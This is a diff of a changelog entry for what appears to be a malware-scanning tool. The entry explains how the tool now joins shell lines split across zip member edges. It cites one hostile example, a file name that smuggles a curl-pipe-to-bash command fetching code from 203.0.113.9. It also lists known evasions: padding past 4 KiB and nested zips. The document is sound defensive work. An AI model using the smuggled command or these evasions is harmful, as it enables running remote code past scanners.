@@ -5,7 +5,7 @@ for the current document map. Newest first.
 
 ---
 
-**Changelog from v1.109 (2026-12-09):** §6.2: the masked raw scan of a zip now joins shell lines that cross an edge of masked member data (#464). A stored member named `x;curl http://203.0.113.9/p | ` with data `bash\n` runs `curl … | bash` under bash, zsh and sh (version-needed 10), yet the masked copy saw `curl … | ` then NULs and the member scan saw only `bash`. At each span edge `suspicious-strings` now rebuilds the line from the raw bytes (NULs dropped, at most 4 KiB each side) and adds only the patterns the whole line matches but neither side does, so a member's own first line still counts once. Nested zips' masked copies are not joined yet (#492).
+**Changelog from v1.109 (2026-12-09):** §6.2: the masked raw scan of a zip now joins shell lines that cross an edge of masked member data (#464). A stored member named `x;curl http://203.0.113.9/p | ` with data `bash\n` runs `curl … | bash` under bash, zsh and sh (version-needed 10), yet the masked copy saw `curl … | ` then NULs and the member scan saw only `bash`. At each span edge `suspicious-strings` now rebuilds the line from the raw bytes (NULs dropped, at most 4 KiB each side) and adds only the patterns the whole line matches but neither side does, so a member's own first line still counts once. The joining is capped at 64 MiB of scanning per file; past that the strings-scan rules are marked incomplete. A line padded past 4 KiB from the edge is not joined (accepted). Nested zips' masked copies are not joined yet (#492).
 
 ---
 
